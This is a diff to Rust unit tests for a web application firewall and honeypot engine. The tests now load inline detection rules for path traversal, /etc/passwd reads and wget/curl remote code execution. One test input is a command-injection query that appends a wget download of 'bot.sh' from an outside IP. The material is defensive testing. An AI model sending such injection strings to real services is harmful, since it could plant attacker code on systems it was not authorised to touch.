@@ -937,7 +937,12 @@ mod tests {
         let headers = HeaderMap::new();
 
         // 1. WAF triggers on path traversal targeting `.env` and yields WafVerdict::Evilpot
-        let crs = CompiledCrsEngine::compile(&[], &[]);
+        let (test_rules, _) = exposure_core::crs::parse_crs_conf(
+            "REQUEST-930-APPLICATION-ATTACK-LFI.conf",
+            r#"SecRule REQUEST_URI|ARGS "@rx (?i)(?:\.\./|/etc/passwd)" "id:930100,phase:2,block,msg:'Path Traversal',tag:'attack-lfi',severity:'CRITICAL'"
+SecRule REQUEST_URI|ARGS "@rx (?i)(?:wget[\s+]+http|curl[\s+]+http|;\s*sh)" "id:932100,phase:2,block,msg:'RCE',tag:'attack-rce',severity:'CRITICAL'""#,
+        );
+        let crs = CompiledCrsEngine::compile(&test_rules, &[]);
         let verdict = crs.inspect_head(
             &waf_cfg,
             "/download",
@@ -1028,7 +1033,12 @@ mod tests {
         let ip: IpAddr = "203.0.113.55".parse().unwrap();
         let headers = HeaderMap::new();
         let query = "host=127.0.0.1;wget+http://198.51.100.200/bot.sh+-O+/tmp/bot.sh";
-        let crs = CompiledCrsEngine::compile(&[], &[]);
+        let (test_rules, _) = exposure_core::crs::parse_crs_conf(
+            "REQUEST-930-APPLICATION-ATTACK-LFI.conf",
+            r#"SecRule REQUEST_URI|ARGS "@rx (?i)(?:\.\./|/etc/passwd)" "id:930100,phase:2,block,msg:'Path Traversal',tag:'attack-lfi',severity:'CRITICAL'"
+SecRule REQUEST_URI|ARGS "@rx (?i)(?:wget[\s+]+http|curl[\s+]+http|;\s*sh)" "id:932100,phase:2,block,msg:'RCE',tag:'attack-rce',severity:'CRITICAL'""#,
+        );
+        let crs = CompiledCrsEngine::compile(&test_rules, &[]);
         let finding = match crs.inspect_head(&waf_cfg, "/ping", Some(query), &headers) {
             WafVerdict::Evilpot(f) => f,
             other => panic!("expected WafVerdict::Evilpot, got {other:?}"),
